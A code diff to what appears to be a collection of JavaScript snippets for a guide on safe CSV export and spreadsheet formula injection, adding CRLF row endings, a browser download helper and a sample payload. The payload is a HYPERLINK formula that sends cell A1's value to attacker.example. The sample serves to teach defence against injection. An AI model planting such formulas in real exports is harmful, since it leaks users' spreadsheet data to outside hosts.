@@ -2309,7 +2309,8 @@ function csvField(value) {
 
 function toCsv(rows, separator = ",") {
   if (![",", ";", "\t", "|"].includes(separator)) throw new RangeError("Use , ; tab or |");
-  return rows.map((row) => row.map(csvField).join(separator)).join("\r\n") + "\r\n";
+  // Every row ends with CRLF, so no rows give an empty file.
+  return rows.map((row) => row.map(csvField).join(separator) + "\r\n").join("");
 }
 '''
 
@@ -2361,4 +2362,24 @@ sheet.A4;   // { t: "s", v: "'=1+2" }: text, no formula
 FI_LO_CMD = r'''# Open export.csv the way LibreOffice Calc does with "Evaluate formulas"
 # on, and save the result as export.xlsx so you can inspect the cells.
 soffice --headless --infilter="CSV:44,34,76,1" --convert-to xlsx export.csv
+'''
+
+FI_PAYLOAD = r'''// A note a user could type into your app. Opened as a formula, the cell
+// shows a "Details" link whose address carries the value of cell A1.
+const note = '=HYPERLINK("https://attacker.example/?d="&A1,"Details")';
+'''
+
+FI_DOWNLOAD = r'''// Browser only: save the text from toCsv as a file.
+function downloadCsv(csv, filename) {
+  const blob = new Blob([csv], { type: "text/csv;charset=utf-8" });
+  const url = URL.createObjectURL(blob);
+  const link = document.createElement("a");
+  link.href = url;
+  link.download = filename;
+  link.click();
+  // Release the blob after the click has started the download.
+  setTimeout(() => URL.revokeObjectURL(url), 0);
+}
+
+downloadCsv(toCsv(rows), "export.csv");
 '''
